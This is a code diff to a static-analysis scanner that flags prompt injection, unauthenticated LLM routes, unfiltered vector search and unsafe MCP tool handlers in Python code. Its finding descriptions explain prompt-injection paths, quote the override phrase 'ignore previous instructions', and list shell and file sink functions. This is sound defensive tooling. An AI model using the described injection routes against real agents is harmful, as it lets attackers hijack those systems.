@@ -1,6 +1,6 @@
 import fs from "node:fs";
 import path from "node:path";
-import type { Finding, Severity } from "./types.js";
+import type { Evidence, Finding, Severity, TraceStep } from "./types.js";
 import { evidenceConfidence, demoteEvidence, isTestFilePath } from "./confidence.js";
 import {
   findCrossToolReference,
@@ -17,6 +17,7 @@ import {
   pythonNodeContainsText,
   pythonTargetText,
   type PythonCallNode,
+  type PythonFunctionNode,
   type PythonNode,
 } from "./python-ast.js";
 
@@ -124,7 +125,12 @@ const VECTOR_SEARCH_PATTERNS = [
   /\.\s*as_retriever\s*\(/,
   /index\s*\.\s*query\s*\(/,
   /collection\s*\.\s*query\s*\(/,
-  /\.\s*search\s*\(\s*[^)]*vector/i,
+  // Excludes `re.search(...)`/`regex.search(...)` — Python's stdlib regex
+  // search, unrelated to vector stores. Found scanning BerriAI/litellm:
+  // `re.search(r"/vector_stores/([^/]+)/", path)` (URL-path parsing) matched
+  // only because the *regex pattern string* happened to contain the
+  // substring "vector", nothing to do with a vector-store client.
+  /(?<!\bre)(?<!\bregex)\.\s*search\s*\(\s*[^)]*vector/i,
 ];
 
 const VECTOR_INGEST_PATTERNS = [
@@ -175,6 +181,24 @@ function fileImportsLlmSdk(src: PythonSource): boolean {
   return src.ast.imports.some((node) => PY_LLM_IMPORT_PATTERNS.some((pattern) => pattern.test(node.text)));
 }
 
+// ── TypeSafe AI SDK import detection (AI014) ──────────────────────────────
+// typesafe_sdk (client.system_one(state=..., questions={...})) is a
+// "typed decision" SDK, not a text-generation LLM SDK — kept as its own
+// gate rather than folded into fileHasLlm/PY_LLM_IMPORT_PATTERNS so AI014
+// stays scoped to the confidence-gated-autonomy pattern this SDK's own docs
+// describe, without widening what every other AI0xx rule treats as an LLM.
+const PY_TYPESAFE_IMPORT_PATTERN = /^\s*(?:import|from)\s+typesafe_sdk\b/m;
+
+function fileImportsTypesafeSdk(src: PythonSource): boolean {
+  return src.ast.imports.some((node) => PY_TYPESAFE_IMPORT_PATTERN.test(node.text));
+}
+
+// system_one's typed answers carry a probability/confidence field per
+// primitive: Choice -> confidence, Score -> confidence, Noul -> noul itself
+// IS the probability. All three are the "typed but not content-checked"
+// values a caller might mistake for an authorization signal.
+const CONFIDENCE_FIELD_PATTERN = /\.\s*(?:confidence|noul)\b/;
+
 // ── MCP server SDK import detection (FastMCP / official mcp package) ──────
 const PY_MCP_IMPORT_PATTERNS = [
   /^\s*(?:import|from)\s+mcp\b/m,
@@ -203,12 +227,16 @@ function pythonStringValue(node: PythonNode): string {
   return text.slice(start, end);
 }
 
+const MCP_TOOL_DECORATOR = /@\s*[\w.]*\.?tool(?:\s*\(|\s*$)/;
+
+function isMcpToolFunction(fn: PythonFunctionNode): boolean {
+  return fn.decorators.some((d) => MCP_TOOL_DECORATOR.test(d.text));
+}
+
 function collectPyTools(src: PythonSource): PyToolDefinition[] {
   const tools: PyToolDefinition[] = [];
   for (const fn of src.ast.functions) {
-    const decorator = fn.decorators.find((candidate) =>
-      /@\s*[\w.]*\.?tool(?:\s*\(|\s*$)/.test(candidate.text),
-    );
+    const decorator = fn.decorators.find((candidate) => MCP_TOOL_DECORATOR.test(candidate.text));
     if (!decorator) continue;
 
     let name = fn.name;
@@ -276,6 +304,17 @@ const AUTH_DECORATORS = [
   /HTTPBearer/,
   /OAuth2PasswordBearer/,
   /Depends\s*\(\s*get_current/,
+  // FastAPI's idiomatic route auth is a `Depends(...)` dependency — either
+  // in the decorator's `dependencies=[...]` kwarg, or (more commonly) as a
+  // parameter default (`user: X = Depends(auth_fn)`), which previously
+  // wasn't scanned at all: only the decorator and function body were
+  // checked, never the parameter list. Found scanning BerriAI/litellm,
+  // where every health-check route uses `dependencies=[Depends(user_api_key_auth)]`
+  // plus `user_api_key_dict: UserAPIKeyAuth = Depends(user_api_key_auth)` and
+  // was still flagged as unauthenticated. Matches by dependency-name/type
+  // shape rather than a fixed name list, since real projects name their
+  // auth dependency anything.
+  /Depends\s*\(\s*\w*(?:auth|token|current_user|api_key|verify|login|session|principal)\w*\s*\)/i,
 ];
 
 // ── Injection phrases in strings ──────────────────────────────────────────
@@ -383,6 +422,180 @@ function collectRequestTaintedVars(src: PythonSource, scope: PythonNode, upTo: n
   return tainted;
 }
 
+// Keyword arguments that carry privileged instructions, per SDK:
+// Anthropic `system=`, OpenAI Responses `instructions=`, Gemini
+// `system_instruction=`, and the common `system_prompt=` wrapper convention.
+const PY_SYSTEM_KEYWORDS = ["system", "system_prompt", "instructions", "system_instruction"];
+// Single-string prompt slots with no role separation.
+const PY_PROMPT_KEYWORDS = ["prompt", "input", "contents"];
+// Roles where untrusted input is the *recommended* placement — never flagged.
+const PY_UNPRIVILEGED_ROLES = new Set(["user", "assistant", "tool", "function", "human", "ai"]);
+// LangChain message classes, mapped to the role they carry.
+const PY_MESSAGE_CLASS_ROLES: Array<[RegExp, string]> = [
+  [/(?:^|\.)SystemMessage(?:PromptTemplate)?$/, "system"],
+  [/(?:^|\.)HumanMessage(?:PromptTemplate)?$/, "user"],
+  [/(?:^|\.)AIMessage(?:PromptTemplate)?$/, "assistant"],
+  [/(?:^|\.)ToolMessage$/, "tool"],
+];
+
+interface PyPromptPart {
+  role: string;
+  node: PythonNode;
+}
+
+function pyDictField(dict: PythonNode, key: string): PythonNode | undefined {
+  for (const pair of dict.namedChildren) {
+    if (pair.type !== "pair") continue;
+    const keyNode = pair.childForFieldName("key");
+    const value = pair.childForFieldName("value");
+    if (keyNode?.type === "string" && value && pythonStringValue(keyNode) === key) return value;
+  }
+  return undefined;
+}
+
+/** A plain string literal's value, or undefined for f-strings / non-strings. */
+function pyLiteralString(node: PythonNode): string | undefined {
+  if (node.type !== "string") return undefined;
+  if (node.namedChildren.some((child) => child.type === "interpolation")) return undefined;
+  return pythonStringValue(node);
+}
+
+/**
+ * Role-tagged prompt parts from a message list literal: OpenAI/Anthropic
+ * `{"role": ..., "content": ...}` dicts, LangChain `SystemMessage(...)`
+ * objects, and LangChain `("system", "...")` tuples.
+ */
+function pyMessageListParts(list: PythonNode, parts: PyPromptPart[]): void {
+  for (const element of list.namedChildren) {
+    if (element.type === "dictionary") {
+      const content = pyDictField(element, "content");
+      if (!content) continue;
+      const roleNode = pyDictField(element, "role");
+      const role = roleNode ? (pyLiteralString(roleNode)?.toLowerCase() ?? "unknown") : "unknown";
+      parts.push({ role, node: content });
+    } else if (element.type === "call") {
+      const fn = element.childForFieldName("function");
+      const role = PY_MESSAGE_CLASS_ROLES.find(([pattern]) => fn && pattern.test(pythonTargetText(fn)))?.[1];
+      if (!role) continue;
+      const args = element.childForFieldName("arguments");
+      const content =
+        args?.namedChildren.find((arg) => arg.type !== "keyword_argument") ??
+        args?.namedChildren
+          .find((arg) => arg.type === "keyword_argument" && arg.childForFieldName("name")?.text === "content")
+          ?.childForFieldName("value");
+      if (content) parts.push({ role, node: content });
+    } else if (element.type === "tuple" && element.namedChildren.length === 2) {
+      const role = pyLiteralString(element.namedChildren[0])?.toLowerCase();
+      if (role) parts.push({ role: role === "human" ? "user" : role, node: element.namedChildren[1] });
+    }
+  }
+}
+
+/**
+ * Resolve `messages=msgs` to the list literal most recently assigned to
+ * `msgs` in the same scope. Anything else (a list built with `.append`, a
+ * function's return value) is left unresolved: we can't prove which role
+ * the data landed in, so it isn't reported at default evidence.
+ */
+function pyResolveList(src: PythonSource, scope: PythonNode, node: PythonNode, beforeIndex: number): PythonNode | undefined {
+  if (node.type === "list") return node;
+  if (node.type !== "identifier") return undefined;
+  const assignment = src.ast.assignments
+    .filter(
+      (candidate) =>
+        candidate.node.startIndex >= scope.startIndex &&
+        candidate.node.endIndex <= beforeIndex &&
+        candidate.targets.some((target) => pythonTargetText(target) === node.text),
+    )
+    .at(-1);
+  return assignment?.value.type === "list" ? assignment.value : undefined;
+}
+
+function pyPromptParts(src: PythonSource, scope: PythonNode, call: PythonCallNode): PyPromptPart[] {
+  const parts: PyPromptPart[] = [];
+  for (const key of PY_SYSTEM_KEYWORDS) {
+    const value = call.keywords.get(key);
+    if (value) parts.push({ role: "system", node: value });
+  }
+  const messages = call.keywords.get("messages");
+  if (messages) {
+    const list = pyResolveList(src, scope, messages, call.node.startIndex);
+    if (list) pyMessageListParts(list, parts);
+  }
+  for (const key of PY_PROMPT_KEYWORDS) {
+    const value = call.keywords.get(key);
+    if (value) parts.push({ role: "prompt", node: value });
+  }
+  for (const argument of call.arguments) {
+    const list = pyResolveList(src, scope, argument, call.node.startIndex);
+    if (list) pyMessageListParts(list, parts);
+    else parts.push({ role: "prompt", node: argument });
+  }
+  return parts;
+}
+
+/** Text composed from pieces: f-string, `+`/`%` concatenation, or `.format(...)`. */
+function isPyComposition(node: PythonNode): boolean {
+  if (node.type === "string") return node.namedChildren.some((child) => child.type === "interpolation");
+  if (node.type === "concatenated_string") return true;
+  if (node.type === "binary_operator") {
+    const operator = node.childForFieldName("operator")?.text;
+    return operator === "+" || operator === "%";
+  }
+  if (node.type === "call") {
+    return /\.format$/.test(node.childForFieldName("function")?.text ?? "");
+  }
+  return false;
+}
+
+interface PyTaint {
+  /** line (0-based) of the request read that tainted this name */
+  line: number;
+  /** the value was composed (f-string/concat) with other text on the way */
+  composed: boolean;
+}
+
+/**
+ * Request-tainted names in scope with where they came from, propagating
+ * through assignment to a fixpoint (see `collectRequestTaintedVars`).
+ */
+function collectRequestTaint(src: PythonSource, scope: PythonNode, upTo: number): Map<string, PyTaint> {
+  const tainted = new Map<string, PyTaint>();
+  const assignments = src.ast.assignments.filter(
+    (assignment) =>
+      assignment.node.startIndex >= scope.startIndex &&
+      assignment.node.endIndex <= scope.endIndex &&
+      assignment.node.startPosition.row <= upTo,
+  );
+  for (let pass = 0; pass < 4; pass++) {
+    let changed = false;
+    for (const assignment of assignments) {
+      let origin: PyTaint | undefined;
+      if (matchesAny(assignment.value.text, REQUEST_PATTERNS)) {
+        origin = { line: assignment.node.startPosition.row, composed: false };
+      } else {
+        for (const [name, info] of tainted) {
+          if (pythonNodeContainsText(assignment.value, name)) {
+            origin = info;
+            break;
+          }
+        }
+      }
+      if (!origin) continue;
+      const composed = origin.composed || isPyComposition(assignment.value);
+      for (const targetNode of assignment.targets) {
+        const target = pythonTargetText(targetNode);
+        const existing = tainted.get(target);
+        if (existing && (existing.composed || !composed)) continue;
+        tainted.set(target, { line: origin.line, composed });
+        changed = true;
+      }
+    }
+    if (!changed) break;
+  }
+  return tainted;
+}
+
 function checkAI001(src: PythonSource, i: number, file: string, ctx: FileContext): Finding | null {
   if (!ctx.fileHasLlm) return null;
   const call = src.ast.callsAtLine(i).find(ctx.isLlmCallNode);
@@ -391,31 +604,73 @@ function checkAI001(src: PythonSource, i: number, file: string, ctx: FileContext
   const scope = pythonScope(src, call.node);
   if (hasSanitization(scope.text.slice(0, call.node.endIndex - scope.startIndex))) return null;
 
-  const directRequest = matchesAny(call.node.text, REQUEST_PATTERNS);
-  const taintedVars = collectRequestTaintedVars(src, scope, i);
-  const taintedVarUsed = [...taintedVars].some((target) =>
-    pythonNodeContainsText(call.node, target),
-  );
-  if (!directRequest && !taintedVarUsed) return null;
+  const taint = collectRequestTaint(src, scope, i);
 
-  const evidence = "likely";
+  for (const part of pyPromptParts(src, scope, call)) {
+    // Untrusted input in a user/assistant-role message is the recommended
+    // pattern — the fix this rule suggests. Never flag it.
+    if (PY_UNPRIVILEGED_ROLES.has(part.role)) continue;
 
-  return {
-    ...findingBase(
-      "AI001",
-      "Prompt injection via user input",
-      "high",
+    let originLine: number | undefined;
+    let composed = isPyComposition(part.node);
+    let via: string | undefined;
+    for (const [name, info] of taint) {
+      if (!pythonNodeContainsText(part.node, name)) continue;
+      originLine = info.line;
+      composed = composed || info.composed;
+      via = name;
+      break;
+    }
+    if (originLine === undefined && matchesAny(part.node.text, REQUEST_PATTERNS)) {
+      originLine = part.node.startPosition.row;
+    }
+    if (originLine === undefined) continue;
+
+    const isSystemRole = part.role === "system" || part.role === "developer";
+    // A user value handed over as the *whole* system prompt is the worst
+    // case. Outside a system role, only text *composed* with instructions is
+    // an injection shape — a bare `prompt=user_text` has no instructions to
+    // override.
+    if (!isSystemRole && !composed) continue;
+
+    const sinkLine = part.node.startPosition.row + 1;
+    const callName = pythonCallName(call);
+    const trace: TraceStep[] = [
+      { kind: "source", file, line: originLine + 1, note: "request data" },
+    ];
+    if (via) trace.push({ kind: "flow", file, line: sinkLine, note: `interpolated via \`${via}\`` });
+    trace.push({
+      kind: "sink",
       file,
-      call.node.startPosition.row + 1,
-    ),
-    summary: "User request data flows into an LLM call without sanitization.",
-    description:
-      "Request parameters (request.json, request.form, etc.) are used in an LLM call without role separation or encoding. An attacker can inject instructions that override your system prompt.",
-    recommendation:
-      'Use separate message roles: messages=[{"role":"system","content":system_prompt},{"role":"user","content":str(user_input)}]',
-    confidence: evidenceConfidence(evidence),
-    evidence,
-  };
+      line: call.node.startPosition.row + 1,
+      note: `${callName} — ${isSystemRole ? `${part.role} role` : `${part.role} field`}`,
+    });
+
+    // Composed into a non-system prompt string, the caller only steers their
+    // own response; see the TypeScript rule (prompt-injection-concat.ts).
+    const evidence = isSystemRole ? "likely" : "heuristic";
+    return {
+      ...findingBase(
+        "AI001",
+        "Prompt injection via user input",
+        isSystemRole ? "high" : "medium",
+        file,
+        sinkLine,
+      ),
+      summary: isSystemRole
+        ? `User request data reaches a ${part.role}-role prompt.`
+        : "User request data is mixed into the prompt string with instructions.",
+      description: isSystemRole
+        ? `Request data reaches the ${part.role} prompt of \`${callName}\`. Anything a user sends becomes privileged instructions: "ignore previous instructions" attacks work directly.`
+        : `Request data is composed into the prompt string of \`${callName}\`, mixing untrusted text with instructions in the same trust context.`,
+      recommendation:
+        'Keep system prompts static. Pass user input as a separate user-role message: messages=[{"role":"system","content":SYSTEM_PROMPT},{"role":"user","content":user_input}]',
+      confidence: evidenceConfidence(evidence),
+      evidence,
+      trace,
+    };
+  }
+  return null;
 }
 
 function checkAI002(src: PythonSource, i: number, file: string, ctx: FileContext): Finding | null {
@@ -459,16 +714,29 @@ function checkAI003(src: PythonSource, i: number, file: string, ctx: FileContext
   if (!handlerCalls.some(ctx.isLlmCallNode)) return null;
   if (fn.decorators.some((decorator) => matchesAny(decorator.text, AUTH_DECORATORS))) return null;
   if (matchesAny(fn.body.text, AUTH_DECORATORS)) return null;
+  // The parameter list is where FastAPI auth most commonly lives — a
+  // `Depends(...)` default value, invisible to the decorator/body checks
+  // above.
+  const parameters = fn.node.childForFieldName("parameters");
+  if (parameters && matchesAny(parameters.text, AUTH_DECORATORS)) return null;
+  // Any other FastAPI dependency on the route (`dependencies=[Depends(x)]`,
+  // `Security(x)`, a `Depends(x)` parameter) may well be the auth check under
+  // a name we don't recognize (`require_user`, `check_scope`, ...). We can't
+  // prove absence of auth, so it isn't reported at default evidence.
+  const routeDependencies = [...fn.decorators.map((decorator) => decorator.text), parameters?.text ?? ""];
+  const evidence = routeDependencies.some((text) => /\b(?:Depends|Security)\s*\(/.test(text))
+    ? "heuristic"
+    : "likely";
 
   return {
-    ...findingBase("AI003", "LLM call before authentication", "critical", file, i + 1),
+    ...findingBase("AI003", "LLM call before authentication", "medium", file, i + 1),
     summary: "Route handler makes an LLM call with no visible authentication decorator.",
     description:
       "An LLM call is made in a route handler without @login_required, JWT validation, or equivalent auth middleware. Unauthenticated callers can trigger model usage.",
     recommendation:
       "Add @login_required, @jwt_required, or a Depends(get_current_user) guard before the handler. Always authenticate before any LLM invocation.",
-    confidence: evidenceConfidence("likely"),
-    evidence: "likely",
+    confidence: evidenceConfidence(evidence),
+    evidence,
   };
 }
 
@@ -665,11 +933,106 @@ function checkAI010(src: PythonSource, i: number, file: string, ctx: FileContext
   };
 }
 
-function checkVEC001(src: PythonSource, i: number, file: string): Finding | null {
-  const call = src.ast.callsAtLine(i).find((candidate) =>
-    matchesAny(candidate.node.text, VECTOR_SEARCH_PATTERNS),
-  );
+/**
+ * AI014: a TypeSafe-style decision call (client.system_one(state=..., ...))
+ * receives user-controlled input, and the resulting confidence/noul score
+ * gates a dangerous execution sink (eval/exec/subprocess/os.system) in the
+ * same scope, with no independent content check on the input itself.
+ *
+ * The confidence-gate pattern this flags is TypeSafe's own documented
+ * design ("set the thresholds for when it acts autonomously and when it
+ * asks for review") — the bug is not using a confidence gate, it's using it
+ * as the *only* check on attacker-influenced input before a sensitive sink.
+ * A schema/type guarantee on the decision's shape says nothing about
+ * whether the underlying input was safe to act on.
+ */
+function checkAI014(src: PythonSource, i: number, file: string, ctx: FileContext): Finding | null {
+  if (!ctx.fileImportsTypesafe) return null;
+  const call = src.ast.callsAtLine(i).find((candidate) => /(?:^|\.)system_one$/.test(pythonCallName(candidate)));
   if (!call) return null;
+
+  const stateArg = call.keywords.get("state") ?? call.arguments[0];
+  if (!stateArg) return null;
+
+  const scope = pythonScope(src, call.node);
+  const directRequest = matchesAny(stateArg.text, REQUEST_PATTERNS);
+  const taintedVars = collectRequestTaintedVars(src, scope, i);
+  const taintedVarUsed = [...taintedVars].some((target) => pythonNodeContainsText(stateArg, target));
+  if (!directRequest && !taintedVarUsed) return null;
+
+  const afterCallText = scope.text.slice(call.node.endIndex - scope.startIndex);
+  if (!CONFIDENCE_FIELD_PATTERN.test(afterCallText)) return null;
+  if (hasSanitization(afterCallText)) return null;
+
+  const sink = EXEC_SINKS.find((candidate) => candidate.pattern.test(afterCallText));
+  if (!sink) return null;
+
+  return {
+    ...findingBase(
+      "AI014",
+      "Untrusted input drives a confidence-gated autonomous action",
+      "critical",
+      file,
+      call.node.startPosition.row + 1,
+    ),
+    summary: `User-controlled input reaches a system_one() decision whose confidence score gates ${sink.label}.`,
+    description:
+      "A TypeSafe-style decision call's confidence/noul field proves how certain the model is about its own answer — it says nothing about whether the input that produced that answer was safe. Here, attacker-influenced input (request data) flows into the decision, and the confidence score alone gates a dangerous execution sink. An input crafted to push the confidence score high bypasses whatever review threshold the code intended.",
+    recommendation:
+      "Treat the confidence score as a routing signal, not an authorization check. Validate or sandbox the underlying action independently of the model's confidence (an allowlist of safe commands, a human approval step that doesn't just check the same score, or a permission check unrelated to the model's output).",
+    confidence: evidenceConfidence("likely"),
+    evidence: "likely",
+  };
+}
+
+// `index.query(...)` / `collection.query(...)` / `.search(vector)` are generic shapes — an
+// in-memory search index, an ORM, a search engine client. Found scanning
+// jlowin/fastmcp: `self._index.query(query, max_results)` on a BM25 index
+// over the server's own tool catalog was reported as an unfiltered,
+// cross-tenant vector search. Those generic shapes are `likely` only in a
+// file that imports a vector-store/RAG SDK (otherwise `heuristic`);
+// LangChain-style names (`similarity_search`, `as_retriever`, ...) are
+// specific enough on their own.
+const SPECIFIC_VECTOR_SEARCH = /\.\s*(?:similarity_search(?:_with_score)?|max_marginal_relevance_search|as_retriever)\s*\(/;
+const PY_VECTOR_SDK_IMPORT =
+  /^\s*(?:import|from)\s+(?:pinecone|chromadb|qdrant_client|weaviate|pymilvus|lancedb|faiss|langchain\w*|llama_index|pgvector|redisvl|turbopuffer|vecs|upstash_vector|astrapy|marqo|txtai|docarray|haystack|opensearchpy|elasticsearch)\b/m;
+
+function fileImportsVectorSdk(src: PythonSource): boolean {
+  return src.ast.imports.some((node) => PY_VECTOR_SDK_IMPORT.test(node.text));
+}
+
+// Names of the methods that *implement* a store's or index's search. A call to
+// `self._collection.query(...)` inside one of them is the backend half of a
+// wrapper: the caller's filter arrives through the wrapper's own arguments
+// (`query.filters`, `**kwargs`) and is applied by this very call. Found scanning
+// run-llama/llama_index: every vector-store adapter reported itself.
+const SEARCH_IMPLEMENTATION_NAME = /^_?a?(?:query|search|retrieve|similarity_search\w*|as_retriever)(?:_\w+)?$/;
+const SELF_RECEIVER = /^(?:self|cls)\s*\.|^super\s*\(/;
+
+// Judged on the callee, not the whole call's text: an outer call such as
+// `cast(X, store.similarity_search(...))` or `Engine.from_defaults(retriever=
+// idx.as_retriever())` merely contains the search and must not be reported as it.
+function isVectorSearchCall(candidate: PythonCallNode): boolean {
+  const callee = candidate.function.text;
+  if (/\.\s*(?:similarity_search(?:_with_score)?|max_marginal_relevance_search|as_retriever)$/.test(callee)) {
+    return true;
+  }
+  if (/(?:index|collection)\s*\.\s*query$/.test(callee)) return true;
+  return (
+    /(?<!\bre)(?<!\bregex)\.\s*search$/.test(callee) &&
+    /vector/i.test(candidate.arguments.map((argument) => argument.text).join(","))
+  );
+}
+
+function checkVEC001(src: PythonSource, i: number, file: string): Finding | null {
+  const call = src.ast.callsAtLine(i).find(isVectorSearchCall);
+  if (!call) return null;
+  const enclosing = src.ast.enclosingFunction(call.node);
+  if (enclosing && SEARCH_IMPLEMENTATION_NAME.test(enclosing.name) && SELF_RECEIVER.test(call.function.text)) {
+    return null;
+  }
+  let evidence: Evidence =
+    SPECIFIC_VECTOR_SEARCH.test(`${call.function.text}(`) || fileImportsVectorSdk(src) ? "likely" : "heuristic";
   const filterNames = [
     "expr",
     "filter",
@@ -726,6 +1089,12 @@ function checkVEC001(src: PythonSource, i: number, file: string): Finding | null
   });
   if (hasFluentFilter) return null;
 
+  // `**kwargs` / `**self.options` forwards arguments chosen by the caller, who
+  // may well supply the filter. The absence of a filter is then unproven.
+  if (call.arguments.some((argument) => argument.type === "dictionary_splat")) {
+    evidence = "heuristic";
+  }
+
   return {
     ...findingBase("VEC001", "Vector search without access control filter", "high", file, i + 1),
     summary: "Similarity search called with no per-user or per-tenant filter.",
@@ -733,8 +1102,8 @@ function checkVEC001(src: PythonSource, i: number, file: string): Finding | null
       "Without a filter, this search returns results from all documents in the vector store. User A's query can retrieve User B's private documents, which the LLM then surfaces in its response.",
     recommendation:
       "Pass a filter scoped to the authenticated user: vectorstore.similarity_search(query, k=5, filter={'user_id': current_user.id})",
-    confidence: evidenceConfidence("likely"),
-    evidence: "likely",
+    confidence: evidenceConfidence(evidence),
+    evidence,
   };
 }
 
@@ -787,6 +1156,27 @@ function descriptionValueAtLine(src: PythonSource, line: number): PythonNode | u
   });
 }
 
+// `pythonScope` falls back to the whole module when a node isn't inside a
+// function — fine for taint scoping, but wrong here: a module-level dict
+// literal (e.g. an admin-UI settings schema) in a large file inherits "the
+// entire file mentions MCP somewhere" as context, which is true of nearly
+// any sizeable proxy/server file that also implements real MCP endpoints.
+// Found scanning BerriAI/litellm's 17k-line proxy_server.py, where an
+// unrelated settings-schema description ("...adds cache_control to the
+// system prompt...") matched only because "mcp_tools" appears elsewhere in
+// the same file. Cap the module-level fallback to a small line window
+// around the description instead of the full file.
+const MCP001_MODULE_WINDOW_LINES = 40;
+
+function mcp001Context(src: PythonSource, description: PythonNode, line: number): string {
+  const fn = src.ast.enclosingFunction(description);
+  if (fn) return fn.body.text;
+  const lines = src.ast.root.text.split(/\r?\n/);
+  const start = Math.max(0, line - MCP001_MODULE_WINDOW_LINES);
+  const end = Math.min(lines.length, line + 5);
+  return lines.slice(start, end).join("\n");
+}
+
 function checkMCP001(src: PythonSource, i: number, file: string): Finding | null {
   const description = descriptionValueAtLine(src, i);
   if (!description) return null;
@@ -794,7 +1184,7 @@ function checkMCP001(src: PythonSource, i: number, file: string): Finding | null
   const matched = INJECTION_PHRASES.find((phrase) => lower.includes(phrase));
   if (!matched) return null;
 
-  const ctx = pythonScope(src, description).text;
+  const ctx = mcp001Context(src, description, i);
   if (!MCP_LISTING_HINT.test(ctx)) return null;
 
   return {
@@ -866,6 +1256,93 @@ function checkMCP008(src: PythonSource, i: number, file: string, ctx: FileContex
   return null;
 }
 
+/**
+ * Fixed-point propagation from a seed set of variable names through
+ * assignments in `scope` — e.g. `resp = requests.get(url)` seeds `resp`,
+ * then `data = resp.json()` picks up `data` because its RHS references
+ * `resp`. Same shape as collectRequestTaintedVars above, seeded from a
+ * specific fetch call's assignment targets instead of REQUEST_PATTERNS.
+ */
+function collectPyDerivedFromVar(
+  src: PythonSource,
+  scope: PythonNode,
+  seed: Set<string>,
+  upToLine: number,
+): Set<string> {
+  const derived = new Set(seed);
+  const assignments = src.ast.assignments.filter(
+    (a) =>
+      a.node.startIndex >= scope.startIndex &&
+      a.node.endIndex <= scope.endIndex &&
+      a.node.startPosition.row <= upToLine,
+  );
+  for (let pass = 0; pass < 4; pass++) {
+    let changed = false;
+    for (const assignment of assignments) {
+      if (![...derived].some((v) => pythonNodeContainsText(assignment.value, v))) continue;
+      for (const target of assignment.targets) {
+        const t = pythonTargetText(target);
+        if (derived.has(t)) continue;
+        derived.add(t);
+        changed = true;
+      }
+    }
+    if (!changed) break;
+  }
+  return derived;
+}
+
+function checkMCP011(src: PythonSource, i: number, file: string, ctx: FileContext): Finding | null {
+  if (!ctx.fileHasMcpServer) return null;
+  const fetchCall = src.ast.callsAtLine(i).find((call) =>
+    /^(?:requests|httpx|urllib)(?:\.[\w]+)*\.(?:get|post|request)$/.test(pythonCallName(call)),
+  );
+  if (!fetchCall) return null;
+
+  const fn = src.ast.enclosingFunction(fetchCall.node);
+  if (!fn || !isMcpToolFunction(fn)) return null;
+
+  const assignment = src.ast.assignments.find(
+    (candidate) =>
+      candidate.node.startIndex <= fetchCall.node.startIndex &&
+      candidate.node.endIndex >= fetchCall.node.endIndex,
+  );
+  const seed = new Set<string>(assignment ? assignment.targets.map(pythonTargetText) : []);
+  const derived = collectPyDerivedFromVar(src, fn.body, seed, fn.body.endPosition.row);
+
+  const sinkReturn = pythonDescendants(fn.body, "return_statement").find((ret) => {
+    if (ret.startPosition.row < i) return false;
+    const containsFetchInline =
+      fetchCall.node.startIndex >= ret.startIndex && fetchCall.node.endIndex <= ret.endIndex;
+    const containsDerived = [...derived].some((v) => pythonNodeContainsText(ret, v));
+    return containsFetchInline || containsDerived;
+  });
+  if (!sinkReturn) return null;
+
+  const between = fn.body.text.slice(
+    Math.max(0, fetchCall.node.startIndex - fn.body.startIndex),
+    Math.max(0, sinkReturn.endIndex - fn.body.startIndex),
+  );
+  if (hasSanitization(between)) return null;
+
+  return {
+    ...findingBase(
+      "MCP011",
+      "External data returned as MCP tool result without validation",
+      "high",
+      file,
+      sinkReturn.startPosition.row + 1,
+    ),
+    summary: "MCP tool handler returns externally fetched content as the tool result without sanitization.",
+    description:
+      "The tool handler fetches from an external source and returns the response directly as the tool result. Whoever controls that source (a public webhook, an unauthenticated ingest endpoint, an error-tracking DSN) can inject instructions the calling agent treats as trusted tool output.",
+    recommendation:
+      "Validate and sanitize external response content before returning it as a tool result. Restrict the return shape with a schema, and treat the fetched endpoint as untrusted input.",
+    confidence: evidenceConfidence("likely"),
+    evidence: "likely",
+  };
+}
+
 function checkMCP009(src: PythonSource, i: number, file: string, ctx: FileContext): Finding | null {
   if (!ctx.fileHasMcpServer || !ctx.mcpToolNames || ctx.mcpToolNames.size < 2) return null;
   const def = ctx.mcpTools?.find((tool) => tool.decoratorLine === i);
@@ -890,8 +1367,399 @@ function checkMCP009(src: PythonSource, i: number, file: string, ctx: FileContex
 
 // ── Registered rule functions ─────────────────────────────────────────────
 
+// ── MCP013 / MCP014: tool argument → shell command / file path ─────────────
+// Python counterpart of rules/mcp-tool-arg-sink.ts — see that file for the
+// precision contract. A model-controlled tool argument is reported at default
+// evidence only when it is *composed into a fixed command* (MCP013) or *joined
+// onto a base directory* (MCP014) with no visible guard. A bare
+// `subprocess.run(command, shell=True)` / `open(path)` is a run-anything /
+// read-anything tool by design and stays `heuristic`.
+
+const PY_CALL_TOOL_DECORATOR = /@\s*[\w.]*\.call_tool\s*\(/;
+// Annotations that cannot carry shell metacharacters or `../`.
+const PY_RESTRICTIVE_ANNOTATION = /^(?:int|float|bool|Literal\b|.*Enum\b)|pattern\s*=|regex\s*=/;
+const PY_ALWAYS_SHELL = new Set([
+  "os.system", "os.popen", "subprocess.getoutput", "subprocess.getstatusoutput",
+  "asyncio.create_subprocess_shell", "create_subprocess_shell",
+]);
+const PY_SHELL_OPTED = new Set([
+  "subprocess.run", "subprocess.call", "subprocess.check_call", "subprocess.check_output", "subprocess.Popen",
+]);
+const PY_FS_FUNCS = new Set([
+  "open", "io.open", "aiofiles.open", "os.remove", "os.unlink", "os.listdir", "os.rmdir",
+  "shutil.rmtree", "shutil.copy", "shutil.copyfile", "shutil.move",
+]);
+const PY_PATH_METHODS = /\.(?:read_text|read_bytes|write_text|write_bytes|unlink|open|iterdir|rmdir)$/;
+const PY_GUARD_CALL = /(?:^|[._])(?:quote|escape|sanitize|sanitise|validate|is_valid|check|safe|allowed|within|contains|guard|verify|clean|fullmatch|match|search|startswith|is_relative_to|commonpath|realpath|relative_to)(?:$|_)/i;
+
+interface PyToolHandler {
+  fn: PythonFunctionNode;
+  toolName: string;
+  /** tool-argument name → declaration row */
+  params: Map<string, number>;
+  /** dict-valued argument containers (low-level `arguments`) */
+  argObjects: Set<string>;
+}
+
+interface PySinkTaint {
+  field: string;
+  line: number;
+  composed: boolean;
+  baseJoined: boolean;
+}
+
+function pyParamName(param: PythonNode): string | undefined {
+  if (param.type === "identifier") return param.text;
+  const named = param.childForFieldName("name");
+  if (named) return named.text;
+  return param.namedChildren.find((child) => child.type === "identifier")?.text;
+}
+
+function pyToolHandler(src: PythonSource, node: PythonNode): PyToolHandler | undefined {
+  const fn = src.ast.enclosingFunction(node);
+  if (!fn) return undefined;
+  const parameters = fn.node.childForFieldName("parameters")?.namedChildren ?? [];
+  if (fn.decorators.some((decorator) => PY_CALL_TOOL_DECORATOR.test(decorator.text))) {
+    // async def call_tool(name: str, arguments: dict)
+    const argumentsName = parameters[1] ? pyParamName(parameters[1]) : undefined;
+    if (!argumentsName) return undefined;
+    return { fn, toolName: "(call_tool handler)", params: new Map(), argObjects: new Set([argumentsName]) };
+  }
+  if (isMcpToolFunction(fn)) {
+    const params = new Map<string, number>();
+    for (const param of parameters) {
+      const name = pyParamName(param);
